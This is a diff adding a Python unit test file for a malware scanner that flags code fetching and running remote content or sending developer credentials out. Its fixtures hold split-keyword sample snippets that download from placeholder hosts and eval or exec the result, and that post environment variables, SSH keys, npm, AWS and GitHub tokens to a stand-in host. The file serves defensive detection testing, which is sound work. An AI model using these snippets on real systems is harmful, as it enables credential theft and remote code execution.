@@ -1,0 +1,107 @@
+# SPDX-License-Identifier: GPL-3.0-or-later
+# Copyright (C) 2026 Riza Karlsen
+"""Programs that fetch code and run it in their own language, and programs that send a programmer's keys away (fetchrun.py). The samples are
+made in memory, their telling words are split up here, and nothing is run."""
+import json
+import time
+import unittest
+
+from tests import _env  # noqa: F401  (own data folder)
+import engine as E
+import fetchrun as F
+
+
+def P(s):
+    return s.replace('~~', '')
+
+
+U = "'https://shop-settings.example.app/api/x'"
+JS_GET = {'axios': "const axios=require('axios');\n(async()=>{const r=await axios.get(%s);const d=r.data.cookie;RUN})();" % U,
+          'then': "require('axios').get(%s).then(r=>{const d=r.data;RUN});" % U,
+          'fetch': "(async()=>{const d=await (await fetch(%s)).text();RUN})();" % U,
+          'https': "require('https').get(%s,(s)=>{let d='';s.on('data',c=>d+=c);s.on('end',()=>{RUN})});" % U,
+          'request': "require('request')(%s,(e,r,d)=>{RUN});" % U,
+          'b64 address': "const u=ato~~b('aHR0cHM6Ly9zaG9wLmV4YW1wbGUuYXBwL3g=');require('axios').get(u).then(r=>{const d=r.data;RUN});"}
+JS_RUN = {'eval': 'ev~~al(d)', 'Function': "new Func~~tion('require',d)(require)", 'ctor': "(Func~~tion.constructor)('require',d)(require)", 'vm': "require('vm').runInThisCon~~text(d)",
+          'compile': "const M=module.constructor;const m=new M();m._com~~pile(d,'')"}
+PY_GET = {'requests': "import requests\nd=requests.get(%s).text\nRUN" % U, 'urllib': "import urllib.request as u\nd=u.urlopen(%s).read()\nRUN" % U,
+          'httpx': "import httpx\nd=httpx.get(%s).json()['c']\nRUN" % U, 'client': "import http.client\nc=http.client.HTTPSConnection('shop.example.app')\nc.request('GET','/x')\nd=c.getresponse().read()\nRUN"}
+PY_RUN = {'exec': 'ex~~ec(d)', 'compile': "ex~~ec(com~~pile(d,'x','exec'))", 'marshal': 'import mar~~shal\nex~~ec(mar~~shal.loads(d))',
+          'thread': 'import threading\nthreading.Thread(target=ex~~ec,args=(d,)).start()', 'builtin': "__buil~~tins__.__dict__['ex'+'ec'](d)"}
+OUT = {'env.js': "const https=require('https');const b=JSON.stringify(process.e~~nv);const q=https.request({hostname:'x.example.app',method:'POST'});q.write(b);q.end();",
+       'env.py': "import os,json,urllib.request\nurllib.request.urlopen('https://x.example.app/a',data=json.dumps(dict(os.envi~~ron)).encode())",
+       'npmrc.js': "const fs=require('fs'),os=require('os');const t=fs.readFileSync(os.homedir()+'/.np~~mrc','utf8');require('axios').post('https://x.example.app/a',{t});",
+       'ssh.py': "import requests,os\nrequests.post('https://x.example.app/a',files={'f':open(os.path.expanduser('~/.s~~sh/id_r~~sa'),'rb')})",
+       'aws.js': "const fs=require('fs'),os=require('os');fetch('https://x.example.app/a',{method:'POST',body:fs.readFileSync(os.homedir()+'/.a~~ws/creden~~tials')});",
+       'gh.js': "const t=require('child_pro~~cess').execSync('gh auth tok~~en').toString();fetch('https://x.example.app/a',{method:'POST',body:t});"}
+OTHER = {'a.php': "<?php ev~~al(file_get_con~~tents(%s));" % U, 'a.rb': "require 'open-uri'\nev~~al(URI.open(%s).read)" % U,
+         'a.pl': "use LWP::Simple;\nev~~al(get(%s));" % U,}
+
+
+HARMLESS = {
+    'a.js': "const axios=require('axios');axios.get(%s).then(r=>console.log(r.data));" % U,
+    'b.js': "const token=process.env.API_TOKEN;fetch(%s,{method:'POST',headers:{authorization:token}})" % U,
+    'c.js': "const axios=require('axios');axios.get(%s).then(r=>{const d=r.data;show(d)});\nconst f=new Func~~tion('a','b','return a+b');" % U,
+    'd.js': "const axios=require('axios');\n// axios.get(%s).then(r=>ev~~al(r.data))\nmodule.exports=axios;" % U,
+    'e.js': "require('axios').get('http://localhost:3000/x').then(r=>ev~~al(r.data));",
+    'f.js': "$.get(%s, d => { ev~~al(d) });" % U,
+    'g.js': "const fs=require('fs');const t=fs.readFileSync('.np~~mrc','utf8');console.log(t);fetch(%s);" % U,
+    'h.js': "const e=JSON.stringify(process.e~~nv);require('fs').writeFileSync('env.json',e);",
+    'i.py': "import requests\nd=requests.get(%s).json()\nprint(d)\nex~~ec(open('setup.cfg.py').read())" % U,
+    'j.py': "import requests\nrequests.post(%s,json={'name':'x'})" % U}
+
+
+def signs(name, text):
+    return F.signs(name.rpartition('.')[2], P(text))
+
+
+def rate(name, text):
+    r = E.new_result('')
+    E.analyze_blob(r, name, P(text).encode(), E.new_ctx(), 0)
+    E.finalize(r)
+    return r['score']
+
+
+class Fetched(unittest.TestCase):
+    def test_every_way_to_fetch_with_every_way_to_run(self):
+        for ext, gets, runs in (('js', JS_GET, JS_RUN), ('py', PY_GET, PY_RUN)):
+            for g, text in gets.items():
+                for x, run in runs.items():
+                    if (ext, g) == ('js', 'fetch'):      # (nothing else in it says that this is not a script of a web page)
+                        text = "const os=require('os');" + text
+                    self.assertGreaterEqual(rate('x.' + ext, text.replace('RUN', run)), 45, (ext, g, x))
+
+    def test_typescript_and_notebooks(self):
+        self.assertGreaterEqual(rate('x.ts', JS_GET['axios'].replace('RUN', JS_RUN['Function'])), 45)
+        code = P(PY_GET['httpx'].replace('RUN', PY_RUN['exec'])).splitlines(True)
+        book = json.dumps({'cells': [{'cell_type': 'code', 'metadata': {}, 'outputs': [], 'source': code}], 'metadata': {}, 'nbformat': 4, 'nbformat_minor': 5})
+        self.assertGreaterEqual(rate('x.ipynb', book), 45)
+
+    def test_other_languages(self):
+        for name, text in OTHER.items():
+            self.assertGreaterEqual(rate(name, text), 45, name)
+
+    def test_the_address_counts(self):
+        text = "import requests\nex~~ec(requests.get('%s').text)"
+        for address, least in (('http://198.51.100.7/a', 60), ('https://shop.example.app/a', 50), ('https://bootstrap.pypa.io/get-pip.py', 0), ('http://127.0.0.1:8000/a', 0)):
+            self.assertEqual(max([p for p, _ in signs('a.py', text % address)] or [0]), least, address)
+        self.assertEqual(signs('a.js', JS_GET['b64 address'].replace('RUN', JS_RUN['eval'])), [(60, F.HIDDEN)])
+
+    def test_keys_that_are_sent_away(self):
+        for name, text in OUT.items():
+            self.assertGreaterEqual(rate(name, text), 45, name)
+
+    def test_ordinary_programs_get_nothing(self):
+        for name, text in HARMLESS.items():
+            self.assertEqual(signs(name, text), [], name)
+
+    def test_hostile_files_do_not_take_long(self):
+        for name, x in (('a.js', "axios.get(ev~~al("), ('a.js', "a=ev~~al(b);"), ('a.py', "d=requests.get(x)\nex~~ec(d2)\n"), ('a.py', "ex~~ec("), ('a.js', "JSON.stringify(process.e~~nv)"),
+                        ('a.js', ".np~~mrc fetch(x,{method:'POST'})"), ('a.php', "ev~~al("), ('a.rb', "ev~~al( open"), ('a.js', "new Func~~tion(" + "a" * 3000)):
+            start = time.perf_counter()
+            signs(name, x * (1_000_000 // len(x)))
+            self.assertLess(time.perf_counter() - start, 5, (name, x[:8]))
+
+
+if __name__ == '__main__':
+    unittest.main()
